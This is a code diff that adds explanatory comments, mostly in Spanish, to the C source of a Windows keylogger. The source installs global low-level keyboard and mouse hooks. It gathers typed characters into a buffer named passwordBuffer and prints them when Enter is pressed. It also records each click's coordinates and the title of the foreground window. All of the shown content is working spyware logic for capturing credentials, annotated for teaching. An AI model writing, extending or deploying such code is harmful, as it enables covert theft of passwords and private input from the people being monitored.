@@ -3,27 +3,27 @@
 
 #define MONITOR_TIME 20000
 
-HHOOK g_KeyLogger = NULL;
-HHOOK g_MouseLogger = NULL;
+HHOOK g_KeyLogger = NULL; // hook global keyboard
+HHOOK g_MouseLogger = NULL; // hook global Keyboard
 
 
-WCHAR passwordBuffer[256] = { 0 };
-int bufferIndex = 0;
+WCHAR passwordBuffer[256] = { 0 }; // Buffer para cada caracter pulsado x el usuario
+int bufferIndex = 0; // Indice para pasar al siguiente caracter
 
 LRESULT MouseCallBack(int nCode, WPARAM wParam, LPARAM lParam) {
 
-	MSLLHOOKSTRUCT* mouseData = (MSLLHOOKSTRUCT*)lParam;
+	MSLLHOOKSTRUCT* mouseData = (MSLLHOOKSTRUCT*)lParam; // Esctructura útil para obtener coordenadas del click.
 
-	if (wParam == WM_LBUTTONDOWN) {
-		POINT pt = mouseData->pt;
+	if (wParam == WM_LBUTTONDOWN) { // Click Izquierdo?
+		POINT pt = mouseData->pt; // Save coordenadas
 
 		// Obtener la ventana en primer plano
 		HWND hWnd = GetForegroundWindow();
 
-		CHAR windowTitle[256] = { 0 };
+		CHAR windowTitle[256] = { 0 }; // Buffer para el título de la ventana
 		GetWindowTextA(hWnd, windowTitle, sizeof(windowTitle));
 
-		printf("Click en X: %d Y: %d - Ventana: %s\n", pt.x, pt.y, windowTitle);
+		printf("Click en X: %d Y: %d - Ventana: %s\n", pt.x, pt.y, windowTitle); // Imprimimos las coordenadas del Click y la ventana actual del usuario.
 	}
 
 	if (wParam == WM_RBUTTONDOWN) {
@@ -57,40 +57,42 @@ LRESULT MouseCallBack(int nCode, WPARAM wParam, LPARAM lParam) {
 
 LRESULT HookCallBack(int nCode, WPARAM wParam, LPARAM lParam) {
 
-	KBDLLHOOKSTRUCT* keyData = (KBDLLHOOKSTRUCT*)lParam;
+	KBDLLHOOKSTRUCT* keyData = (KBDLLHOOKSTRUCT*)lParam; // Esctructura útil para obtener el vkCode de las teclas.
 
+	// Hay un evento para procesar? Filtra por las teclas presionadas. 
 	if (nCode == HC_ACTION && wParam == WM_KEYDOWN) {
-		if (keyData->vkCode == VK_RETURN) {
-			printf("Input capturado: %ls \n", passwordBuffer);
-			memset(passwordBuffer, 0, sizeof(passwordBuffer));
-			bufferIndex = 0;
+		if (keyData->vkCode == VK_RETURN) { // el usuario presiono ENTER?
+			printf("Input capturado: %ls \n", passwordBuffer); // Imprimes el output guardado.
+			memset(passwordBuffer, 0, sizeof(passwordBuffer)); // Reset Buffer
+			bufferIndex = 0; // Reset Index
 		}
 
-		else if (keyData->vkCode == VK_BACK && bufferIndex > 0) {
-			bufferIndex--;
-			passwordBuffer[bufferIndex] = L'\0';
+		else if (keyData->vkCode == VK_BACK && bufferIndex > 0) { // Usuario presionó la tecla BACK (Borrar) y hay caracteres en el index? 
+			bufferIndex--;										// retrocedes el index
+			passwordBuffer[bufferIndex] = L'\0';               // y pones un NULL.
 		}
 
+		// Ignoramos todas estas teclas que se pulsan
 		else if (keyData->vkCode == VK_SHIFT ||
 			keyData->vkCode == VK_LSHIFT ||
 			keyData->vkCode == VK_RSHIFT ||
 			keyData->vkCode == VK_CONTROL ||
 			keyData->vkCode == VK_MENU) {
-			// ignorar teclas
 		}
 		
 		else {
 
-			BYTE keyState[256] = { 0 };
-			GetKeyboardState(keyState);
+			BYTE keyState[256] = { 0 }; // buffer 256 bytes para guardar el estado de una tecla.
+			GetKeyboardState(keyState); 
 
 			// Detectar Shift
-			if (GetAsyncKeyState(VK_SHIFT) & 0x8000)
-				keyState[VK_SHIFT] = 0x80;
+			if (GetAsyncKeyState(VK_SHIFT) & 0x8000) // lee el estado del SHIFT
+				keyState[VK_SHIFT] = 0x80;  // Si esta activo lo guarda en el Array.
 
-			keyState[VK_CAPITAL] = (BYTE)(GetKeyState(VK_CAPITAL) & 0x01);
+			keyState[VK_CAPITAL] = (BYTE)(GetKeyState(VK_CAPITAL) & 0x01); // Devuelve el estado de CAPSLOCK si esta activo o no
 
-			WCHAR buffer[2] = { 0 };
+			// Convertir el codigo de las teclas en caracter real, leyendo el estado del SHIFT o CAPSLOCK
+			WCHAR buffer[2] = { 0 }; //
 			ToUnicode(keyData->vkCode, keyData->scanCode, keyState, buffer, 2, 0);
 			if (buffer[0] != 0)
 				passwordBuffer[bufferIndex++] = buffer[0];
@@ -107,6 +109,7 @@ BOOL KeyLogger() {
 
 	MSG Msg = { 0 };
 
+	// Creamos el hook para el keyboard
 	g_KeyLogger = SetWindowsHookExW(
 		WH_KEYBOARD_LL,
 		(HOOKPROC)HookCallBack,
@@ -114,6 +117,7 @@ BOOL KeyLogger() {
 		NULL
 	);
 
+	// Creamos otro hook para el Mouse Click
 	g_MouseLogger = SetWindowsHookExW(WH_MOUSE_LL,(HOOKPROC)MouseCallBack, NULL, NULL);
 
 
